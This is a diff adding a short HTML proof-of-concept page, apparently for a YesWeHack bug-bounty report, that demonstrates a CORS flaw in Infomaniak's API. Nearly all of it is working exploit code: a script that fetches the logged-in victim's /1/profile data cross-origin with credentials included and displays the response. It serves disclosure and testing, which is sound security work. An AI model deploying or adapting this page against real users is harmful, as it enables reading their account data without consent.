@@ -1,0 +1,34 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Infomaniak I-1 CORS PoC (YesWeHack test)</title>
+<style>body{font-family:sans-serif;max-width:640px;margin:40px auto;padding:0 16px}button{font-size:16px;padding:10px 16px}pre{background:#f4f4f4;padding:12px;white-space:pre-wrap;word-break:break-all}</style>
+</head>
+<body>
+<h1>Infomaniak I-1 CORS PoC</h1>
+<p>Victim session must be logged in to Infomaniak in this same browser first. This page fetches <code>https://api.infomaniak.com/1/profile</code> cross-origin with <code>credentials: include</code>.</p>
+<p>Origin of this page: <code id="origin"></code></p>
+<button id="go">Fetch /1/profile (credentials: include)</button>
+<p>Status: <b id="status">not run yet</b></p>
+<pre id="out">(response will appear here)</pre>
+<script>
+document.getElementById('origin').textContent = location.origin;
+document.getElementById('go').addEventListener('click', async () => {
+  const out = document.getElementById('out');
+  const st = document.getElementById('status');
+  st.textContent = 'fetching...';
+  out.textContent = '';
+  try {
+    const r = await fetch('https://api.infomaniak.com/1/profile', { credentials: 'include' });
+    st.textContent = r.status + ' ' + r.statusText;
+    const t = await r.text();
+    out.textContent = t.slice(0, 2000);
+  } catch (e) {
+    st.textContent = 'fetch error';
+    out.textContent = String(e);
+  }
+});
+</script>
+</body>
+</html>
